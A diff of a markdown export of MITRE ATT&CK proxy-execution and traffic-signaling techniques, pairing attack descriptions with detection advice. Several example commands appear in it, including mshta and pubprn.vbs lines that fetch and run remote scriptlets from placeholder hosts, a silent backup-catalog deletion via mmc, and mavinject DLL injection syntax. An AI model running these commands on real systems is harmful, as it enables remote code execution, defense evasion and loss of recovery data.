 >> * To detect [Bypass User Account Control](https://attack.mitre.org/techniques/T1548/002) via an auto-elevated COM interface - Event 10 (ProcessAccess) where CallTrace contains CMLUA.dll and/or Event 12 or 13 (RegistryEvent) where TargetObject contains CMMGR32.exe. Also monitor for events, such as the creation of processes (Sysmon Event 1), that involve auto-elevated CMSTP COM interfaces such as CMSTPLUA (3E5FC7F9-9A51-4367-9063-A120244FBEC7) and CMLUAUTIL (3E000D72-A845-4CD9-BD83-80C07C3B881F).
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -6585,7 +6152,6 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1218.001 - System Binary Proxy Execution: Compiled HTML File</summary>
@@ -6597,7 +6163,6 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >> Adversaries may abuse Compiled HTML files (.chm) to conceal malicious code. CHM files are commonly distributed as part of the Microsoft HTML Help system. CHM files are compressed compilations of various content such as HTML documents, images, and scripting/web related programming languages such VBA, JScript, Java, and ActiveX. (Citation: Microsoft HTML Help May 2018) CHM content is displayed using underlying components of the Internet Explorer browser (Citation: Microsoft HTML Help ActiveX) loaded by the HTML Help executable program (hh.exe). (Citation: Microsoft HTML Help Executable Program)
 >> 
 >> A custom CHM file containing embedded payloads could be delivered to a victim then triggered by [User Execution](https://attack.mitre.org/techniques/T1204). CHM execution may also bypass application application control on older and/or unpatched systems that do not account for execution of binaries through hh.exe. (Citation: MsitPros CHM Aug 2017) (Citation: Microsoft CVE-2017-8625 Aug 2017)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -6605,8 +6170,7 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >> Monitor and analyze the execution and arguments of hh.exe. (Citation: MsitPros CHM Aug 2017) Compare recent invocations of hh.exe with prior history of known good arguments to determine anomalous and potentially adversarial activity (ex: obfuscated and/or malicious commands). Non-standard process execution trees may also indicate suspicious or malicious behavior, such as if hh.exe is the parent process for suspicious processes and activity relating to other adversarial techniques.
 >> 
 >> Monitor presence and use of CHM files, especially if they are not typically used within an environment.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -6621,7 +6185,6 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1218.002 - System Binary Proxy Execution: Control Panel</summary>
@@ -6637,7 +6200,6 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >> Malicious Control Panel items can be delivered via [Phishing](https://attack.mitre.org/techniques/T1566) campaigns(Citation: TrendMicro CPL Malware Jan 2014)(Citation: TrendMicro CPL Malware Dec 2013) or executed as part of multi-stage malware.(Citation: Palo Alto Reaver Nov 2017) Control Panel items, specifically CPL files, may also bypass application and/or file extension allow lists.
 >> 
 >> Adversaries may also rename malicious DLL files (.dll) with Control Panel file extensions (.cpl) and register them to <code>HKCU\Software\Microsoft\Windows\CurrentVersion\Control Panel\Cpls</code>. Even when these registered DLLs do not comply with the CPL file specification and do not export <code>CPlApplet</code> functions, they are loaded and executed through its <code>DllEntryPoint</code> when Control Panel is executed. CPL files not exporting <code>CPlApplet</code> are not directly executable.(Citation: ESET InvisiMole June 2020)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -6651,8 +6213,7 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >> * Some Control Panel items are extensible via Shell extensions registered in <code>HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Controls Folder\{name}\Shellex\PropertySheetHandlers</code> where {name} is the predefined name of the system item.(Citation: Microsoft Implementing CPL)
 >> 
 >> Analyze new Control Panel items as well as those present on disk for malicious content. Both executable and CPL formats are compliant Portable Executable (PE) images and can be examined using traditional tools and methods, pending anti-reverse-engineering techniques.(Citation: TrendMicro CPL Malware Jan 2014)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -6670,7 +6231,6 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1218.015 - System Binary Proxy Execution: Electron Applications</summary>
@@ -6684,14 +6244,12 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >> Due to the functional mechanics of Electron (such as allowing apps to run arbitrary commands), adversaries may also be able to perform malicious functions in the background potentially disguised as legitimate tools within the framework.(Citation: Electron 1) For example, the abuse of `teams.exe` and `chrome.exe` may allow adversaries to execute malicious commands as child processes of the legitimate application (e.g., `chrome.exe --disable-gpu-sandbox --gpu-launcher="C:\Windows\system32\cmd.exe /c calc.exe`).(Citation: Electron 6-8)
 >> 
 >> Adversaries may also execute malicious content by planting malicious [JavaScript](https://attack.mitre.org/techniques/T1059/007) within Electron applications.(Citation: Electron Security)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -6705,7 +6263,6 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1218.004 - System Binary Proxy Execution: InstallUtil</summary>
@@ -6717,14 +6274,12 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >> Adversaries may use InstallUtil to proxy execution of code through a trusted Windows utility. InstallUtil is a command-line utility that allows for installation and uninstallation of resources by executing specific installer components specified in .NET binaries. (Citation: MSDN InstallUtil) The InstallUtil binary may also be digitally signed by Microsoft and located in the .NET directories on a Windows system: <code>C:\Windows\Microsoft.NET\Framework\v<version>\InstallUtil.exe</code> and <code>C:\Windows\Microsoft.NET\Framework64\v<version>\InstallUtil.exe</code>.
 >> 
 >> InstallUtil may also be used to bypass application control through use of attributes within the binary that execute the class decorated with the attribute <code>[System.ComponentModel.RunInstaller(true)]</code>. (Citation: LOLBAS Installutil)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Use process monitoring to monitor the execution and arguments of InstallUtil.exe. Compare recent invocations of InstallUtil.exe with prior history of known good arguments and executed binaries to determine anomalous and potentially adversarial activity. Command arguments used before and after the InstallUtil.exe invocation may also be useful in determining the origin and purpose of the binary being executed.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -6738,7 +6293,6 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1218.014 - System Binary Proxy Execution: MMC</summary>
@@ -6754,7 +6308,6 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >> Adversaries may use MMC commands to perform malicious tasks. For example, <code>mmc wbadmin.msc delete catalog -quiet</code> deletes the backup catalog on the system (i.e. [Inhibit System Recovery](https://attack.mitre.org/techniques/T1490)) without prompts to the user (Note: <code>wbadmin.msc</code> may only be present by default on Windows Server operating systems).(Citation: win_wbadmin_delete_catalog)(Citation: phobos_virustotal)
 >> 
 >> Adversaries may also abuse MMC to execute malicious .msc files. For example, adversaries may first create a malicious registry Class Identifier (CLSID) subkey, which uniquely identifies a [Component Object Model](https://attack.mitre.org/techniques/T1559/001) class object.(Citation: win_clsid_key) Then, adversaries may create custom consoles with the “Link to Web Address” snap-in that is linked to the malicious CLSID subkey.(Citation: mmc_vulns) Once the .msc file is saved, adversaries may invoke the malicious CLSID payload with the following command: <code>mmc.exe -Embedding C:\path\to\test.msc</code>.(Citation: abusing_com_reg)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -6762,8 +6315,7 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >> Monitor processes and command-line parameters for suspicious or malicious use of MMC. Since MMC is a signed Windows binary, verify use of MMC is legitimate and not malicious. 
 >> 
 >> Monitor for creation and use of .msc files. MMC may legitimately be used to call Microsoft-created .msc files, such as <code>services.msc</code> or <code>eventvwr.msc</code>. Invoking non-Microsoft .msc files may be an indicator of malicious activity. 
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -6778,7 +6330,6 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1218.013 - System Binary Proxy Execution: Mavinject</summary>
@@ -6792,7 +6343,6 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >> Adversaries may abuse mavinject.exe to inject malicious DLLs into running processes (i.e. [Dynamic-link Library Injection](https://attack.mitre.org/techniques/T1055/001)), allowing for arbitrary code execution (ex. <code>C:\Windows\system32\mavinject.exe PID /INJECTRUNNING PATH_DLL</code>).(Citation: ATT Lazarus TTP Evolution)(Citation: Reaqta Mavinject) Since mavinject.exe may be digitally signed by Microsoft, proxying execution via this method may evade detection by security products because the execution is masked under a legitimate process. 
 >> 
 >> In addition to [Dynamic-link Library Injection](https://attack.mitre.org/techniques/T1055/001), Mavinject.exe can also be abused to perform import descriptor injection via its  <code>/HMODULE</code> command-line parameter (ex. <code>mavinject.exe PID /HMODULE=BASE_ADDRESS PATH_DLL ORDINAL_NUMBER</code>). This command would inject an import table entry consisting of the specified DLL into the module at the given base address.(Citation: Mavinject Functionality Deconstructed)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -6800,8 +6350,7 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >> Monitor the execution and arguments of mavinject.exe. Compare recent invocations of mavinject.exe with prior history of known good arguments and injected DLLs to determine anomalous and potentially adversarial activity.
 >> 
 >> Adversaries may rename abusable binaries to evade detections, but the argument <code>INJECTRUNNING</code> is required for mavinject.exe to perform [Dynamic-link Library Injection](https://attack.mitre.org/techniques/T1055/001) and may therefore be monitored to alert malicious activity.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -6815,7 +6364,6 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1218.005 - System Binary Proxy Execution: Mshta</summary>
@@ -6833,7 +6381,6 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >> They may also be executed directly from URLs: <code>mshta http[:]//webserver/payload[.]hta</code>
 >> 
 >> Mshta.exe can be used to bypass application control solutions that do not account for its potential use. Since mshta.exe executes outside of the Internet Explorer's security context, it also bypasses browser security settings. (Citation: LOLBAS Mshta)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -6841,8 +6388,7 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >> Use process monitoring to monitor the execution and arguments of mshta.exe. Look for mshta.exe executing raw or obfuscated script within the command-line. Compare recent invocations of mshta.exe with prior history of known good arguments and executed .hta files to determine anomalous and potentially adversarial activity. Command arguments used before and after the mshta.exe invocation may also be useful in determining the origin and purpose of the .hta file being executed.
 >> 
 >> Monitor use of HTA files. If they are not typically used within an environment then execution of them may be suspicious
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -6858,7 +6404,6 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1218.007 - System Binary Proxy Execution: Msiexec</summary>
@@ -6870,14 +6415,12 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >> Adversaries may abuse msiexec.exe to proxy execution of malicious payloads. Msiexec.exe is the command-line utility for the Windows Installer and is thus commonly associated with executing installation packages (.msi).(Citation: Microsoft msiexec) The Msiexec.exe binary may also be digitally signed by Microsoft.
 >> 
 >> Adversaries may abuse msiexec.exe to launch local or network accessible MSI files. Msiexec.exe can also execute DLLs.(Citation: LOLBAS Msiexec)(Citation: TrendMicro Msiexec Feb 2018) Since it may be signed and native on Windows systems, msiexec.exe can be used to bypass application control solutions that do not account for its potential abuse. Msiexec.exe execution may also be elevated to SYSTEM privileges if the <code>AlwaysInstallElevated</code> policy is enabled.(Citation: Microsoft AlwaysInstallElevated 2018)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Use process monitoring to monitor the execution and arguments of msiexec.exe. Compare recent invocations of msiexec.exe with prior history of known good arguments and executed MSI files or DLLs to determine anomalous and potentially adversarial activity. Command arguments used before and after the invocation of msiexec.exe may also be useful in determining the origin and purpose of the MSI files or DLLs being executed.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -6893,7 +6436,6 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1218.008 - System Binary Proxy Execution: Odbcconf</summary>
@@ -6905,14 +6447,12 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >> Adversaries may abuse odbcconf.exe to proxy execution of malicious payloads. Odbcconf.exe is a Windows utility that allows you to configure Open Database Connectivity (ODBC) drivers and data source names.(Citation: Microsoft odbcconf.exe) The Odbcconf.exe binary may be digitally signed by Microsoft.
 >> 
 >> Adversaries may abuse odbcconf.exe to bypass application control solutions that do not account for its potential abuse. Similar to [Regsvr32](https://attack.mitre.org/techniques/T1218/010), odbcconf.exe has a <code>REGSVR</code> flag that can be misused to execute DLLs (ex: <code>odbcconf.exe /S /A &lbrace;REGSVR "C:\Users\Public\file.dll"&rbrace;</code>). (Citation: LOLBAS Odbcconf)(Citation: TrendMicro Squiblydoo Aug 2017)(Citation: TrendMicro Cobalt Group Nov 2017) 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Use process monitoring to monitor the execution and arguments of odbcconf.exe. Compare recent invocations of odbcconf.exe with prior history of known good arguments and loaded DLLs to determine anomalous and potentially adversarial activity. Command arguments used before and after the invocation of odbcconf.exe may also be useful in determining the origin and purpose of the DLL being loaded.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -6927,7 +6467,6 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1218.009 - System Binary Proxy Execution: Regsvcs/Regasm</summary>
@@ -6939,14 +6478,12 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >> Adversaries may abuse Regsvcs and Regasm to proxy execution of code through a trusted Windows utility. Regsvcs and Regasm are Windows command-line utilities that are used to register .NET [Component Object Model](https://attack.mitre.org/techniques/T1559/001) (COM) assemblies. Both are binaries that may be digitally signed by Microsoft. (Citation: MSDN Regsvcs) (Citation: MSDN Regasm)
 >> 
 >> Both utilities may be used to bypass application control through use of attributes within the binary to specify code that should be run before registration or unregistration: <code>[ComRegisterFunction]</code> or <code>[ComUnregisterFunction]</code> respectively. The code with the registration and unregistration attributes will be executed even if the process is run under insufficient privileges and fails to execute. (Citation: LOLBAS Regsvcs)(Citation: LOLBAS Regasm)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Use process monitoring to monitor the execution and arguments of Regsvcs.exe and Regasm.exe. Compare recent invocations of Regsvcs.exe and Regasm.exe with prior history of known good arguments and executed binaries to determine anomalous and potentially adversarial activity. Command arguments used before and after Regsvcs.exe or Regasm.exe invocation may also be useful in determining the origin and purpose of the binary being executed.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -6960,7 +6497,6 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1218.010 - System Binary Proxy Execution: Regsvr32</summary>
@@ -6974,14 +6510,12 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >> Malicious usage of Regsvr32.exe may avoid triggering security tools that may not monitor execution of, and modules loaded by, the regsvr32.exe process because of allowlists or false positives from Windows using regsvr32.exe for normal operations. Regsvr32.exe can also be used to specifically bypass application control using functionality to load COM scriptlets to execute DLLs under user permissions. Since Regsvr32.exe is network and proxy aware, the scripts can be loaded by passing a uniform resource locator (URL) to file on an external Web server as an argument during invocation. This method makes no changes to the Registry as the COM object is not actually registered, only executed. (Citation: LOLBAS Regsvr32) This variation of the technique is often referred to as a "Squiblydoo" and has been used in campaigns targeting governments. (Citation: Carbon Black Squiblydoo Apr 2016) (Citation: FireEye Regsvr32 Targeting Mongolian Gov)
 >> 
 >> Regsvr32.exe can also be leveraged to register a COM Object used to establish persistence via [Component Object Model Hijacking](https://attack.mitre.org/techniques/T1546/015). (Citation: Carbon Black Squiblydoo Apr 2016)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Use process monitoring to monitor the execution and arguments of regsvr32.exe. Compare recent invocations of regsvr32.exe with prior history of known good arguments and loaded files to determine anomalous and potentially adversarial activity. Command arguments used before and after the regsvr32.exe invocation may also be useful in determining the origin and purpose of the script or DLL being loaded. (Citation: Carbon Black Squiblydoo Apr 2016)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -6997,7 +6531,6 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1218.011 - System Binary Proxy Execution: Rundll32</summary>
@@ -7015,7 +6548,6 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >> Adversaries may also attempt to obscure malicious code from analysis by abusing the manner in which rundll32.exe loads DLL function names. As part of Windows compatibility support for various character sets, rundll32.exe will first check for wide/Unicode then ANSI character-supported functions before loading the specified function (e.g., given the command <code>rundll32.exe ExampleDLL.dll, ExampleFunction</code>, rundll32.exe would first attempt to execute <code>ExampleFunctionW</code>, or failing that <code>ExampleFunctionA</code>, before loading <code>ExampleFunction</code>). Adversaries may therefore obscure malicious code by creating multiple identical exported function names and appending <code>W</code> and/or <code>A</code> to harmless ones.(Citation: Attackify Rundll32.exe Obscurity)(Citation: Github NoRunDll) DLL functions can also be exported and executed by an ordinal number (ex: <code>rundll32.exe file.dll,#1</code>).
 >> 
 >> Additionally, adversaries may use [Masquerading](https://attack.mitre.org/techniques/T1036) techniques (such as changing DLL file names, file extensions, or function names) to further conceal execution of a malicious payload.(Citation: rundll32.exe defense evasion) 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -7023,8 +6555,7 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >> Use process monitoring to monitor the execution and arguments of rundll32.exe. Compare recent invocations of rundll32.exe with prior history of known good arguments and loaded DLLs to determine anomalous and potentially adversarial activity.
 >> 
 >> Command arguments used with the rundll32.exe invocation may also be useful in determining the origin and purpose of the DLL being loaded. Analyzing DLL exports and comparing to runtime arguments may be useful in uncovering obfuscated function calls.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -7040,7 +6571,6 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1218.012 - System Binary Proxy Execution: Verclsid</summary>
@@ -7052,14 +6582,12 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >> Adversaries may abuse verclsid.exe to proxy execution of malicious code. Verclsid.exe is known as the Extension CLSID Verification Host and is responsible for verifying each shell extension before they are used by Windows Explorer or the Windows Shell.(Citation: WinOSBite verclsid.exe)
 >> 
 >> Adversaries may abuse verclsid.exe to execute malicious payloads. This may be achieved by running <code>verclsid.exe /S /C {CLSID}</code>, where the file is referenced by a Class ID (CLSID), a unique identification number used to identify COM objects. COM payloads executed by verclsid.exe may be able to perform various malicious actions, such as loading and executing COM scriptlets (SCT) from remote servers (similar to [Regsvr32](https://attack.mitre.org/techniques/T1218/010)). Since the binary may be signed and/or native on Windows systems, proxying execution via verclsid.exe may bypass application control solutions that do not account for its potential abuse.(Citation: LOLBAS Verclsid)(Citation: Red Canary Verclsid.exe)(Citation: BOHOPS Abusing the COM Registry)(Citation: Nick Tyrer GitHub) 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Use process monitoring to monitor the execution and arguments of verclsid.exe. Compare recent invocations of verclsid.exe with prior history of known good arguments and loaded files to determine anomalous and potentially adversarial activity. Command arguments used before and after the invocation of verclsid.exe may also be useful in determining the origin and purpose of the payload being executed. Depending on the environment, it may be unusual for verclsid.exe to have a parent process of a Microsoft Office product. It may also be unusual for verclsid.exe to have any child processes or to make network connections or file modifications.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -7073,7 +6601,6 @@ Monitor for file activity (creations, downloads, modifications, etc.), especiall
 >>
 >>```
 >></details>
->
 ></details>
 >
 </details>
@@ -7091,7 +6618,6 @@ Adversaries may use trusted scripts, often signed with certificates, to proxy th
 <details><summary>Detection</summary>
 
 Monitor script processes, such as `cscript`, and command-line parameters for scripts like PubPrn.vbs that may be used to proxy execution of malicious files.
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -7119,14 +6645,12 @@ Monitor script processes, such as `cscript`, and command-line parameters for scr
 >> Adversaries may abuse PubPrn to execute malicious payloads hosted on remote sites.(Citation: Enigma0x3 PubPrn Bypass) To do so, adversaries may set the second <code>script:</code> parameter to reference a scriptlet file (.sct) hosted on a remote site. An example command is <code>pubprn.vbs 127.0.0.1 script:https://mydomain.com/folder/file.sct</code>. This behavior may bypass signature validation restrictions and application control solutions that do not account for abuse of this script.
 >> 
 >> In later versions of Windows (10+), <code>PubPrn.vbs</code> has been updated to prevent proxying execution from a remote site. This is done by limiting the protocol specified in the second parameter to <code>LDAP://</code>, vice the <code>script:</code> moniker which could be used to reference remote code via HTTP(S).
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Monitor script processes, such as `cscript`, and command-line parameters for scripts like PubPrn.vbs that may be used to proxy execution of malicious files.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -7141,7 +6665,6 @@ Monitor script processes, such as `cscript`, and command-line parameters for scr
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1216.002 - System Script Proxy Execution: SyncAppvPublishingServer</summary>
@@ -7159,14 +6682,12 @@ Monitor script processes, such as `cscript`, and command-line parameters for scr
 >> For example,  [PowerShell](https://attack.mitre.org/techniques/T1059/001) commands may be invoked using:(Citation: 5 - appv)
 >> 
 >> `SyncAppvPublishingServer.vbs "n; {PowerShell}"`
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -7181,7 +6702,6 @@ Monitor script processes, such as `cscript`, and command-line parameters for scr
 >>
 >>```
 >></details>
->
 ></details>
 >
 </details>
@@ -7209,7 +6729,6 @@ This technique may also enable [Forced Authentication](https://attack.mitre.org/
 Analyze process behavior to determine if user document applications (such as Office) are performing actions, such as opening network connections, reading files, spawning abnormal child processes (ex: [PowerShell](https://attack.mitre.org/techniques/T1059/001)), or other suspicious actions that could relate to post-compromise behavior.
 
 Monitor .rtf files for strings indicating the <code>&#42;\template</code> control word has been modified to retrieve a URL resource, such as <code>&#42;\template http</code> or <code>&#42;\template \u-</code>.
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -7251,7 +6770,6 @@ Adversaries may also use the Wake-on-LAN feature to turn on powered off systems.
 Record network packets sent to and from the system, looking for extraneous packets that do not belong to established flows.
 
 The Wake-on-LAN magic packet consists of 6 bytes of <code>FF</code> followed by sixteen repetitions of the target system's IEEE address. Seeing this string anywhere in a packet's payload may be indicative of a Wake-on-LAN attempt.(Citation: GitLab WakeOnLAN)
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -7280,14 +6798,12 @@ The Wake-on-LAN magic packet consists of 6 bytes of <code>FF</code> followed by 
 >> This technique has been observed both for the dynamic opening of a listening port as well as the initiating of a connection to a listening server on a different system.
 >> 
 >> The observation of the signal packets to trigger the communication can be conducted through different methods. One means, originally implemented by Cd00r (Citation: Hartrell cd00r 2002), is to use the libpcap libraries to sniff for the packets in question. Another method leverages raw sockets, which enables the malware to use ports that are already open for use by other programs.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Record network packets sent to and from the system, looking for extraneous packets that do not belong to established flows.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -7301,7 +6817,6 @@ The Wake-on-LAN magic packet consists of 6 bytes of <code>FF</code> followed by 
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1205.002 - Traffic Signaling: Socket Filters</summary>
@@ -7315,14 +6830,12 @@ The Wake-on-LAN magic packet consists of 6 bytes of <code>FF</code> followed by 
 >> To establish a connection, an adversary sends a crafted packet to the targeted host that matches the installed filter criteria.(Citation: haking9 libpcap network sniffing) Adversaries have used these socket filters to trigger the installation of implants, conduct ping backs, and to invoke command shells. Communication with these socket filters may also be used in conjunction with [Protocol Tunneling](https://attack.mitre.org/techniques/T1572).(Citation: exatrack bpf filters passive backdoors)(Citation: Leonardo Turla Penquin May 2020)
 >> 
 >> Filters can be installed on any Unix-like platform with `libpcap` installed or on Windows hosts using `Winpcap`.  Adversaries may use either `libpcap` with `pcap_setfilter` or the standard library function `setsockopt` with `SO_ATTACH_FILTER` options. Since the socket connection is not active until the packet is received, this behavior may be difficult to detect due to the lack of activity on a host, low CPU overhead, and limited visibility into raw socket usage.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Identify running processes with raw sockets. Ensure processes listed have a need for an open raw socket and are in accordance with enterprise policy.(Citation: crowdstrike bpf socket filters)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -7336,7 +6849,6 @@ The Wake-on-LAN magic packet consists of 6 bytes of <code>FF</code> followed by 
 >>
 >>```
 >></details>
->
 ></details>
 >
 </details>
@@ -7358,7 +6870,6 @@ Smart App Control is a feature of Windows that blocks applications it considers 
 Monitor for abnormal presence of these or other utilities that enable proxy execution that are typically used for development, debugging, and reverse engineering on a system that is not used for these purposes may be suspicious.
 
 Use process monitoring to monitor the execution and arguments of from developer utilities that may be abused. Compare recent invocations of those binaries with prior history of known good arguments and executed binaries to determine anomalous and potentially adversarial activity. It is likely that these utilities will be used by software developers or for other software development related tasks, so if it exists and is used outside of that context, then the event may be suspicious. Command arguments used before and after invocation of the utilities may also be useful in determining the origin and purpose of the binary being executed.
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -7391,14 +6902,12 @@ Use process monitoring to monitor the execution and arguments of from developer 
 >> Adversaries may also abuse ClickOnce to execute malware via a [Rundll32](https://attack.mitre.org/techniques/T1218/011) script using the command `rundll32.exe dfshim.dll,ShOpenVerbApplication1`.(Citation: LOLBAS /Dfsvc.exe)
 >> 
 >> Additionally, an adversary can move the ClickOnce application file to a remote user’s startup folder for continued malicious code deployment (i.e., [Registry Run Keys / Startup Folder](https://attack.mitre.org/techniques/T1547/001)).(Citation: Burke/CISA ClickOnce BlackHat)(Citation: Burke/CISA ClickOnce Paper)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -7414,7 +6923,6 @@ Use process monitoring to monitor the execution and arguments of from developer 
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1127.003 - Trusted Developer Utilities Proxy Execution: JamPlus</summary>
@@ -7426,14 +6934,12 @@ Use process monitoring to monitor the execution and arguments of from developer 
 >> Adversaries may use `JamPlus` to proxy the execution of a malicious script. `JamPlus` is a build utility tool for code and data build systems. It works with several popular compilers and can be used for generating workspaces in code editors such as Visual Studio.(Citation: JamPlus manual)
 >> 
 >> Adversaries may abuse the `JamPlus` build utility to execute malicious scripts via a `.jam` file, which describes the build process and required dependencies. Because the malicious script is executed from a reputable developer tool, it may subvert application control security systems such as Smart App Control.(Citation: Cyble)(Citation: Elastic Security Labs)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -7446,7 +6952,6 @@ Use process monitoring to monitor the execution and arguments of from developer 
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1127.001 - Trusted Developer Utilities Proxy Execution: MSBuild</summary>
@@ -7458,14 +6963,12 @@ Use process monitoring to monitor the execution and arguments of from developer 
 >> Adversaries may use MSBuild to proxy execution of code through a trusted Windows utility. MSBuild.exe (Microsoft Build Engine) is a software build platform used by Visual Studio. It handles XML formatted project files that define requirements for loading and building various platforms and configurations.(Citation: MSDN MSBuild)
 >> 
 >> Adversaries can abuse MSBuild to proxy execution of malicious code. The inline task capability of MSBuild that was introduced in .NET version 4 allows for C# or Visual Basic code to be inserted into an XML project file.(Citation: MSDN MSBuild)(Citation: Microsoft MSBuild Inline Tasks 2017) MSBuild will compile and execute the inline task. MSBuild.exe is a signed Microsoft binary, so when it is used this way it can execute arbitrary code and bypass application control defenses that are configured to allow MSBuild.exe execution.(Citation: LOLBAS Msbuild)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Use process monitoring to monitor the execution and arguments of MSBuild.exe. Compare recent invocations of those binaries with prior history of known good arguments and executed binaries to determine anomalous and potentially adversarial activity. Command arguments used before and after invocation of the utilities may also be useful in determining the origin and purpose of the binary being executed.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -7479,7 +6982,6 @@ Use process monitoring to monitor the execution and arguments of from developer 
 >>
 >>```
 >></details>
->
 ></details>
 >
 </details>
@@ -7503,7 +7005,6 @@ An example of adversary use of unused AWS regions is to mine cryptocurrency thro
 <details><summary>Detection</summary>
 
